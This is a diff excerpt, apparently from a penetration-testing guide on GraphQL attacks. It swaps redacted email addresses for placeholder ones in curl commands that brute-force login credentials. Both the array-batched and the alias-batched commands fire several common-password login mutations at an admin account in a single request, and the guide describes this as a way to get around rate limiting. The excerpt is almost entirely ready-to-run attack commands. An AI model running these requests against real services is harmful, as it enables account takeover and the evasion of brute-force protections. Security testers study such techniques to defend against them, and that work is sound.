@@ -210,11 +210,11 @@ Use query batching to brute-force credentials or bypass rate limiting.
 curl -s -X POST \
   -H "Content-Type: application/json" \
   -d '[
-    {"query":"mutation{login(email:\"<EMAIL-REDACTED>\",password:\"password1\"){token}}"},
-    {"query":"mutation{login(email:\"<EMAIL-REDACTED>\",password:\"password2\"){token}}"},
-    {"query":"mutation{login(email:\"<EMAIL-REDACTED>\",password:\"password3\"){token}}"},
-    {"query":"mutation{login(email:\"<EMAIL-REDACTED>\",password:\"admin123\"){token}}"},
-    {"query":"mutation{login(email:\"<EMAIL-REDACTED>\",password:\"letmein\"){token}}"}
+    {"query":"mutation{login(email:\"admin@target.com\",password:\"password1\"){token}}"},
+    {"query":"mutation{login(email:\"admin@target.com\",password:\"password2\"){token}}"},
+    {"query":"mutation{login(email:\"admin@target.com\",password:\"password3\"){token}}"},
+    {"query":"mutation{login(email:\"admin@target.com\",password:\"admin123\"){token}}"},
+    {"query":"mutation{login(email:\"admin@target.com\",password:\"letmein\"){token}}"}
   ]' \
   "https://target.example.com/graphql" | jq .
 
@@ -233,7 +233,7 @@ curl -s -X POST \
 # Alias-based batching (same operation, different aliases)
 curl -s -X POST \
   -H "Content-Type: application/json" \
-  -d '{"query":"mutation { a1:login(email:\"<EMAIL-REDACTED>\",password:\"pass1\"){token} a2:login(email:\"<EMAIL-REDACTED>\",password:\"pass2\"){token} a3:login(email:\"<EMAIL-REDACTED>\",password:\"pass3\"){token} }"}' \
+  -d '{"query":"mutation { a1:login(email:\"admin@test.com\",password:\"pass1\"){token} a2:login(email:\"admin@test.com\",password:\"pass2\"){token} a3:login(email:\"admin@test.com\",password:\"pass3\"){token} }"}' \
   "https://target.example.com/graphql" | jq .
 ```
 
